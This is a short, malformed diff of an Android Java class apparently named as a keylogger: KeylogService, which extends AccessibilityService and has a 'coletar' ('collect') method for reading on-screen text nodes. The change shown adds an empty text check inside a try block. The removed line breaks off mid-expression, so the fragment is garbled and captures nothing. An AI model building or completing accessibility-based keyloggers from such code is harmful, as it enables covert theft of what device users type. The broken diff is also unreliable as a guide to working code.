@@ -169,5 +169,11 @@ public class KeylogService extends AccessibilityService {
 
     private void coletar(AccessibilityNodeInfo no, List<String> saida) {
         if (no == null) return;
-        try {
-            if (no.getText
+                try {
+            if (no != null && no.getText() != null && !no.getText().toString().isEmpty()) {
+            }
+        } catch (Exception e) {
+            e.printStackTrace();
+        }
+    }
+}
